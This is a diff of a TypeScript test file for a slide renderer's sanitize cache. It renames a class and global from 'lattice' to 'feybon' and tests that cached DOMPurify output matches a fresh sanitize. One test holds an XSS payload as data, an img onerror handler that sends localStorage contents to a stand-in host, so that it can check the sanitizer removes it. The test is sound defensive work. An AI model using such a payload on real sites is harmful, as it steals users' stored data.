@@ -44,7 +44,7 @@ const LONG_DECK = deckOf(130);
 
 /** One section, and its bytes DEPEND on the source — so two different slides cannot collide. */
 const htmlFor = (src: string) =>
-	`<article class="lattice"><section class="form" id="1"><div class="cell-stage"><h1>${src.replace(/[<&]/g, '')}</h1></div></section></article>`;
+	`<article class="feybon"><section class="form" id="1"><div class="cell-stage"><h1>${src.replace(/[<&]/g, '')}</h1></div></section></article>`;
 
 // Each render waits for the previous write's frame to load; jsdom loads none (src/test/frame-load.ts).
 let restoreFrames: () => void = () => {};
@@ -56,7 +56,7 @@ beforeEach(() => {
 		disconnect = vi.fn();
 	}
 	(globalThis as unknown as { ResizeObserver: unknown }).ResizeObserver = RO;
-	(window as unknown as { LatticePlayground: unknown }).LatticePlayground = { hasTheme: () => false, addThemes: () => {} };
+	(window as unknown as { FeybonPlayground: unknown }).FeybonPlayground = { hasTheme: () => false, addThemes: () => {} };
 	(renderMarkdown as unknown as ReturnType<typeof vi.fn>).mockReset();
 	(renderMarkdown as unknown as ReturnType<typeof vi.fn>).mockImplementation(async (_pg: unknown, src: string) => ({ html: htmlFor(src), css: '' }));
 	(sanitizeSlideHtml as unknown as ReturnType<typeof vi.fn>).mockClear();
@@ -181,7 +181,7 @@ describe('sanitize memo — a repeat render pays no DOMPurify pass', () => {
 		const host = mountHost();
 		await show(r, host, 0);
 		expect(passes()).toBe(1);
-		const huge = `<article class="lattice"><section class="form" id="1"><div class="cell-stage"><p>${'x'.repeat(300_000)}</p></div></section></article>`;
+		const huge = `<article class="feybon"><section class="form" id="1"><div class="cell-stage"><p>${'x'.repeat(300_000)}</p></div></section></article>`;
 		(renderMarkdown as unknown as ReturnType<typeof vi.fn>).mockImplementation(async () => ({ html: huge, css: '' }));
 		await show(r, host, 1);
 		await show(r, host, 2);
@@ -195,7 +195,7 @@ describe('sanitize memo — a repeat render pays no DOMPurify pass', () => {
 		// The count bound alone assumes every entry is slide-sized. These are ~110K code units each,
 		// under the per-entry cap but over the total budget between them, so the memo holds fewer
 		// than 128 and the oldest goes first.
-		const heavy = (src: string) => `<article class="lattice"><section class="form" id="1"><div class="cell-stage"><p>${src.replace(/[<&]/g, '')}${'x'.repeat(110_000)}</p></div></section></article>`;
+		const heavy = (src: string) => `<article class="feybon"><section class="form" id="1"><div class="cell-stage"><p>${src.replace(/[<&]/g, '')}${'x'.repeat(110_000)}</p></div></section></article>`;
 		(renderMarkdown as unknown as ReturnType<typeof vi.fn>).mockImplementation(async (_pg: unknown, src: string) => ({ html: heavy(src), css: '' }));
 		const r = createSingleSlideRenderer(opts);
 		const host = mountHost();
@@ -239,7 +239,7 @@ describe('sanitize memo — a repeat render pays no DOMPurify pass', () => {
 	it('a memo hit is byte-identical to a fresh sanitize (HARD RULE #22)', async () => {
 		// The property the whole memo rests on. Driven through the real renderer with a payload
 		// engine output could carry, then compared against sanitizing the same string cold.
-		const dirty = '<article class="lattice"><section class="form" id="1"><img src=x onerror="fetch(\'//e/?\'+localStorage.k)"><svg><path d="M0 0" vector-effect="non-scaling-stroke"/></svg></section></article>';
+		const dirty = '<article class="feybon"><section class="form" id="1"><img src=x onerror="fetch(\'//e/?\'+localStorage.k)"><svg><path d="M0 0" vector-effect="non-scaling-stroke"/></svg></section></article>';
 		(renderMarkdown as unknown as ReturnType<typeof vi.fn>).mockImplementation(async () => ({ html: dirty, css: '' }));
 		const r = createSingleSlideRenderer(opts);
 		const host = mountHost();
@@ -249,8 +249,8 @@ describe('sanitize memo — a repeat render pays no DOMPurify pass', () => {
 		const second = host.querySelector('iframe')?.getAttribute('srcdoc') ?? '';
 		expect(passes()).toBe(1);
 		// Each full write stamps its own number on <html> (`stampWrite`), so two writes differ there and nowhere else.
-		const unstamped = (doc: string) => doc.replace(/ data-lattice-write="\d+"/, '');
-		expect(second).toMatch(/ data-lattice-write="2"/);
+		const unstamped = (doc: string) => doc.replace(/ data-feybon-write="\d+"/, '');
+		expect(second).toMatch(/ data-feybon-write="2"/);
 		expect(unstamped(second)).toBe(unstamped(first));
 		expect(second).not.toMatch(/onerror/i);
 		expect(second, 'legitimate engine output must survive the memo as it survives the sanitizer').toContain('vector-effect="non-scaling-stroke"');
